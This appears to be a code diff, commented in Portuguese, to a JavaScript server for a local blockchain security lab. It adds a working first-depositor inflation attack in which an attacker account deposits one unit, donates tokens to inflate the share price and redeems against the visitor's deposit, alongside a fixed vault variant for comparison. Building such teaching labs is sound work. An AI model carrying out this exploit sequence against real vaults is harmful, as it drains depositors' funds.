@@ -15,6 +15,8 @@ const ADDR = /^0x[0-9a-fA-F]{40}$/;
 const OWNER_ABI = parseAbi(['function owner() view returns (address)']);
 const PROXY_ABI = parseAbi(['function initialize(address)', 'function sweep(address)']);
 // Artefatos que o navegador pode pedir para implantar com a propria carteira (ataques 5 a 12).
+const ERC20_ABI = parseAbi(['function mint(address,uint256)', 'function approve(address,uint256) returns (bool)', 'function transfer(address,uint256) returns (bool)', 'function balanceOf(address) view returns (uint256)']);
+const VAULT_ABI = parseAbi(['function deposit(uint256,address) returns (uint256)', 'function redeem(uint256,address,address) returns (uint256)', 'function totalAssets() view returns (uint256)', 'function totalSupply() view returns (uint256)', 'function balanceOf(address) view returns (uint256)']);
 const REPLAY_ABI = parseAbi(['function nonce() view returns (uint256)']);
 const LAB_ARTIFACTS = new Set(['UninitializedProxy/VaultLogic', 'UninitializedProxy/VaultProxy', 'UninitializedProxyFixed/VaultLogicFixed', 'UninitializedProxyFixed/VaultProxyFixed']);
 const RPC_ALLOWED = new Set(['eth_chainId', 'net_version', 'eth_blockNumber', 'eth_getBalance', 'eth_getCode', 'eth_call', 'eth_estimateGas', 'eth_gasPrice', 'eth_maxPriorityFeePerGas', 'eth_feeHistory', 'eth_getBlockByNumber', 'eth_getTransactionCount', 'eth_getTransactionReceipt', 'eth_getTransactionByHash', 'eth_sendRawTransaction']);
@@ -31,6 +33,7 @@ export function createShop({ mode: defaultMode, payment, dashboardUrl }) {
   const carts = new Map();   // sid -> { dishId: qty }
   const orders = new Map();  // id -> pedido
   const replayVaults = new Map(); // cofre do ataque 6 -> modo; so assinamos para cofres criados por esta loja
+  const vaults7 = new Map();      // vault do ataque 7 -> modo; so mexemos em vaults criados por esta loja
   const usedTx = new Set();  // txHash ja usados (so a variante fixed consulta)
   let nextId = 1;
 
@@ -184,6 +187,43 @@ export function createShop({ mode: defaultMode, payment, dashboardUrl }) {
         hash = keccak256(encodeAbiParameters([{ type: 'uint256' }, { type: 'address' }, { type: 'address' }, { type: 'uint256' }, { type: 'uint256' }], [BigInt(chain.chainId), vault, to, amount, nonce]));
       }
       return send(200, { sig: await chain.signer.sign({ hash }), amountWei: amount.toString(), nonce: nonce === null ? null : nonce.toString() });
+    }
+    // Ataque 7 (inflacao do 1o depositor): token + vault NOVOS por execucao (o estado se esgota). A Eve e a conta #9;
+    // a vitima e a carteira do visitante (recebe 10.000 tokens de mint aberto e faz approve + deposit sozinha).
+    if (!mock && req.method === 'POST' && (p === '/api/lab/vault/new' || p === '/api/lab/vault/eve')) {
+      try {
+        const body = await readBody(), eve = chain.attacker.account.address, D = chain.parseEther('10000');
+        const tx = async (client, address, abi, functionName, args) => {
+          const r = await chain.pub.waitForTransactionReceipt({ hash: await client.writeContract({ address, abi, functionName, args }) });
+          if (r.status !== 'success') throw new Error(`${functionName} reverteu`);
+        };
+        const deploy = async (name, args) => {
+          const { abi, bytecode } = readArtifact(name === 'MockERC20' ? 'MockERC20' : 'MiniVault', name);
+          return (await chain.pub.waitForTransactionReceipt({ hash: await chain.funder.deployContract({ abi, bytecode, args }) })).contractAddress;
+        };
+        if (p === '/api/lab/vault/new') {
+          if (!ADDR.test(String(body.to))) return send(400, { error: 'endereco invalido' });
+          const token = await deploy('MockERC20', ['Token do cofre', 'TKN']);
+          const vault = await deploy(MODE === 'vulnerable' ? 'MiniVaultVulnerable' : 'MiniVaultFixed', [token]);
+          await tx(chain.funder, token, ERC20_ABI, 'mint', [body.to, D]);        // vitima: 10.000
+          await tx(chain.funder, token, ERC20_ABI, 'mint', [eve, D + 1n]);       // Eve: 10.000 + 1 unidade
+          await tx(chain.attacker, token, ERC20_ABI, 'approve', [vault, 2n ** 256n - 1n]);
+          vaults7.set(vault.toLowerCase(), MODE);
+          return send(200, { vault, token, mode: MODE, eve });
+        }
+        const { vault, action } = body;
+        if (!ADDR.test(String(vault)) || !vaults7.has(String(vault).toLowerCase())) return send(404, { error: 'vault desconhecido: crie um pelo painel' });
+        const token = await chain.pub.readContract({ address: vault, abi: parseAbi(['function asset() view returns (address)']), functionName: 'asset' });
+        if (action === 'inflate') { // 1 unidade vira 1 cota; a doacao direta infla o valor da cota
+          await tx(chain.attacker, vault, VAULT_ABI, 'deposit', [1n, eve]);
+          await tx(chain.attacker, token, ERC20_ABI, 'transfer', [vault, D]);
+        } else if (action === 'redeem') {
+          const shares = await chain.pub.readContract({ address: vault, abi: VAULT_ABI, functionName: 'balanceOf', args: [eve] });
+          await tx(chain.attacker, vault, VAULT_ABI, 'redeem', [shares, eve, eve]);
+        } else return send(400, { error: 'acao invalida' });
+        const eveTokens = await chain.pub.readContract({ address: token, abi: ERC20_ABI, functionName: 'balanceOf', args: [eve] });
+        return send(200, { eveTokens: eveTokens.toString() });
+      } catch (e) { return send(500, { error: e.shortMessage ?? e.message }); }
     }
     // Faucet local: conta #0 (chave PUBLICA do Foundry) manda ETH para a carteira gerada no navegador.
     if (!mock && req.method === 'POST' && p === '/api/faucet') {
